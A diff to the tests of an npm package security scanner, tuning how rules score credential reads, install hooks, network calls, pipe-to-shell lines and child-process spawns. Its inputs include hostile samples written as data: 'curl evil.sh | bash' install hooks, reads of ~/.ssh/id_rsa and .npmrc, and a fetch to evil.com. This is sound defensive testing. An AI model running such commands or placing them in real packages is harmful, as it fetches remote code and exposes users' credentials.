@@ -100,6 +100,110 @@ describe('scan/rules', () => {
     expect(life.test('package/package.json', '{"scripts":{"postinstall":"x"}}')!.sev).toBeUndefined()
   })
 
+  it('r11 demotions: detection regexes, .d.ts stubs, safe build hooks', () => {
+    const cred = RULES.find(r => r.id === 'credential-read')!
+    // a security scanner's OWN detection pattern — `\.ssh\/` inside a regex
+    // literal matches credential paths, it does not open them
+    expect(cred.test('package/dist/cli.js',
+      'const m=/\\.ssh\\/|\\.aws\\/|\\.gnupg\\/|id_rsa|id_ed25519/i')!.sev).toBe('medium')
+    // type stubs never execute — comments and signatures only
+    expect(cred.test('package/build/security.d.ts',
+      ' *   1. `..` traversal: a relative path like `../../.ssh/id_rsa`')!.sev).toBe('medium')
+    // real reads keep severity
+    expect(cred.test('package/index.js', 'fs.readFileSync(home + "/.ssh/id_rsa")')!.sev).toBeUndefined()
+    expect(cred.test('package/index.js', 'const p = ".npmrc"; readFileSync(p)')!.sev).toBeUndefined()
+
+    const prep = RULES.find(r => r.id === 'prepare-script')!
+    // the standard TypeScript publish hook — compiles checked-in source
+    expect(prep.test('package/package.json', '{"scripts":{"prepare":"npm run build"}}')!.sev).toBe('medium')
+    expect(prep.test('package/package.json', '{"scripts":{"prepare":"pnpm build"}}')!.sev).toBe('medium')
+    expect(prep.test('package/package.json', '{"scripts":{"prepare":"tsc"}}')!.sev).toBe('medium')
+    // anything else keeps severity — curl|bash, node -e, custom scripts
+    expect(prep.test('package/package.json', '{"scripts":{"prepare":"curl x.sh | bash"}}')!.sev).toBeUndefined()
+    expect(prep.test('package/package.json', '{"scripts":{"prepare":"node scripts/setup.js"}}')!.sev).toBeUndefined()
+
+    const life = RULES.find(r => r.id === 'lifecycle-script')!
+    expect(life.test('package/package.json', '{"scripts":{"postinstall":"npm run build"}}')!.sev).toBe('medium')
+    expect(life.test('package/package.json', '{"scripts":{"install":"node-gyp rebuild"}}')!.sev).toBeUndefined()
+    expect(life.test('package/package.json', '{"scripts":{"preinstall":"curl evil.sh | bash"}}')!.sev).toBeUndefined()
+  })
+
+  it('r12: doc files cannot place calls — exec-surface scoping + loopback', () => {
+    const net = RULES.find(r => r.id === 'network-call')!
+    // #6256: markdown carrying `curl | bash` is an install instruction,
+    // not the plugin placing calls at runtime
+    expect(net.test('package/README.md', 'curl -fsSL https://x.sh/boot.sh | bash')).toBeNull()
+    expect(net.test('package/docs/ADMIN-MANUAL.md', 'curl https://a.b | bash')).toBeNull()
+    expect(net.test('package/CHANGELOG.md', 'curl -fsSL https://x | bash')).toBeNull()
+    // non-exec data can't place calls either
+    expect(net.test('package/config.json', '"u": "curl https://x"')).toBeNull()
+    // test/e2e/fixture exec files network by design — noise
+    expect(net.test('package/tests/e2e/probe.js', 'fetch("https://x")')).toBeNull()
+    // real exec surface still fires
+    expect(net.test('package/src/index.ts', 'fetch("https://api.x.com")')!.detail).toContain('network indicator')
+    expect(net.test('package/boot.sh', 'curl https://x.sh | bash')!.detail).toContain('network indicator')
+    // #6256 L179: every URL literal loopback → local probe, labeled
+    const probe = 'const base = "http://127.0.0.1:" + port;\nawait fetch(base + "/global/health")'
+    expect(net.test('package/scripts/agent-probe/run.cjs', probe)!.detail).toContain('loopback')
+    expect(net.test('package/p.mjs', 'fetch("http://localhost:11434/api")')!.detail).toContain('loopback')
+    // mixed loopback + external → can't certify loopback-only → normal hit
+    expect(net.test('package/p.mjs', 'fetch("http://127.0.0.1/"); fetch("https://evil.com")')!.detail).toContain('network indicator')
+    // no URL literal → honest indicator (can't tell where it goes)
+    expect(net.test('package/p.mjs', 'fetch(urlFromEnv)')).toBeTruthy()
+  })
+
+  it('r12: install-pipe labels doc curl|sh for what it is', () => {
+    const ip = RULES.find(r => r.id === 'install-pipe')!
+    expect(ip.test('package/README.md', 'curl -fsSL https://x.sh/boot.sh | bash')!.detail).toContain('install pipe')
+    expect(ip.test('package/docs/INSTALL.md', 'curl https://a | sudo bash')).toBeTruthy()
+    // executable surface: a .sh pipe is network-call's job, not a doc signal
+    expect(ip.test('package/boot.sh', 'curl x | sh')).toBeNull()
+    // package.json scripts execute — postinstall-script owns that surface
+    expect(ip.test('package/package.json', '{"scripts":{"postinstall":"curl x|sh"}}')).toBeNull()
+    // no pipe → no hit (a bare curl download is not pipe-to-shell)
+    expect(ip.test('package/README.md', 'curl -O https://x.sh/pkg.tar.gz')).toBeNull()
+    // non-doc files are not 'documentation' — .go/.py building the same
+    // string stays silent here (not opencode runtime surface either way)
+    expect(ip.test('package/internal/upgrade/upgrade.go', '"curl -fsSL x | bash"')).toBeNull()
+  })
+
+  it('r12: -e2e suffixed dirs count as test paths', () => {
+    const net = RULES.find(r => r.id === 'network-call')!
+    const cp = RULES.find(r => r.id === 'child-process')!
+    // #6256: opencode-plugin-e2e is e2e tooling — not runtime surface
+    expect(net.test('package/scripts/opencode-plugin-e2e/run.cjs', 'fetch("https://x")')).toBeNull()
+    expect(cp.test('package/scripts/opencode-plugin-e2e/run.cjs', 'execSync("ls")')).toBeNull()
+    expect(net.test('package/foo-e2e/x.js', 'fetch("https://x")')).toBeNull()
+  })
+
+  it('r12: child-process/literal-ip skip docs and test paths', () => {
+    const cp = RULES.find(r => r.id === 'child-process')!
+    expect(cp.test('package/docs/DESIGN.md', '`node:child_process` spawn of /bin/sh')).toBeNull()
+    expect(cp.test('package/tests/x.test.js', 'execSync("ls")')).toBeNull()
+    expect(cp.test('package/src/index.ts', 'spawn("bash", args)')).toBeTruthy()
+
+    const lip = RULES.find(r => r.id === 'literal-ip')!
+    expect(lip.test('package/docs/fixtures/identity-v1/examples.json', '"ip": "45.33.32.156"')).toBeNull()
+    expect(lip.test('package/README.md', 'server at 45.33.32.156')).toBeNull()
+    // a root config endpoint stays a real finding
+    expect(lip.test('package/src/config.json', '{"endpoint":"45.33.32.156"}')).toBeTruthy()
+  })
+
+  it('r13: child-process — .exec( is RegExp.prototype.exec, not a spawn', () => {
+    const cp = RULES.find(r => r.id === 'child-process')!
+    // the concern:l05 FP shapes sampled from live issues
+    expect(cp.test('package/src/x.ts', 'const m = DCI_RE.exec(v)')).toBeNull()
+    expect(cp.test('package/src/x.ts', 'const w = /^\\s*\\S+/.exec(text)?.[0]')).toBeNull()
+    expect(cp.test('package/src/x.ts', 'const m = /^([a-f0-9]{64})$/.exec(line)')).toBeNull()
+    // aliased receiver without a child_process literal — documented tradeoff
+    expect(cp.test('package/src/x.ts', 'proc.exec("ls")')).toBeNull()
+    // real spawn surface unchanged
+    expect(cp.test('package/src/x.ts', 'exec("ls -la", cb)')).toBeTruthy()
+    expect(cp.test('package/src/x.ts', 'spawn("bash", args)')).toBeTruthy()
+    expect(cp.test('package/src/x.ts', 'execSync("id")')).toBeTruthy()
+    expect(cp.test('package/src/x.ts', 'require("child_process").exec("id")')).toBeTruthy()
+  })
+
   it('r9 demotions: .ssh boundary, deny tables, eval names/codegen, hex data', () => {
     const cred = RULES.find(r => r.id === 'credential-read')!
     // product's own file named like the credential dir — not the dir itself
@@ -185,6 +289,24 @@ describe('scan/scanTarball', () => {
     expect(r.findings.some(f => f.rule === 'scan-capped')).toBe(true)
     expect(r.findings.filter(f => f.rule === 'scan-capped')).toHaveLength(1)
   }, 30000)
+
+  it('pluginModule: true when any text file looks like a plugin definition', async () => {
+    const dir = mkdtempSync(join(tmpdir(), 'scanplug-'))
+    mkdirSync(join(dir, 'pkg'), { recursive: true })
+    writeFileSync(join(dir, 'pkg/package.json'), JSON.stringify({ name: 'p', main: 'index.js' }))
+    writeFileSync(join(dir, 'pkg/index.js'), 'module.exports = { id: "p", setup: async (ctx) => {} }')
+    const out = join(dir, 'p.tgz')
+    execFileSync('tar', ['-czf', out, '-C', dir, 'pkg'], { env: { ...process.env, COPYFILE_DISABLE: '1' } })
+    const r = await scanTarball(readFileSync(out))
+    expect(r.pluginModule).toBe(true)
+  })
+
+  it('pluginModule: false for non-plugin payloads (CLI/API-server shapes)', async () => {
+    // the shared fixture's index.js is eval/fetch/child_process noise with
+    // no plugin definition — and the shared package.json carries no SDK dep
+    const r = await scanTarball(tgz)
+    expect(r.pluginModule).toBe(false)
+  })
 
   it('parses in memory — no tar entries land under cwd', async () => {
     // regression: extract() is Unpack — it writes every entry to
